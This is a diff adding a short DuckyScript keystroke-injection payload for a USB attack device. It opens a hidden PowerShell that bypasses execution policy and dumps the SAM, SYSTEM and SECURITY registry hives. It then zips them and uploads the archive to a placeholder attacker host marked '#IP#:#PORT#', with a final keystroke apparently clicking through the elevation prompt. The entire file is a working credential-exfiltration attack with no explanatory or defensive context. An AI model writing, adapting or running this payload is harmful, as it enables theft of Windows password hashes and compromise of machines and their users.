@@ -1,0 +1,13 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\h';if(Test-Path $o){rm $o -Recurse
+STRING  -Force};mkdir $o|Out-Null;reg save HKLM\SAM ($o+'\SAM') /y|Out-Null;reg save HKLM\SYSTEM
+STRING  ($o+'\SYSTEM') /y|Out-Null;reg save HKLM\SECURITY ($o+'\SECURITY')
+STRING  /y|Out-Null;Compress-Archive -Path ($o+'\*') -DestinationPath ($env:TEMP+'\h.zip')
+STRING  -Force;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\h.zip')|Out-Null"
+ENTER
+DELAY 2500
+ALT y
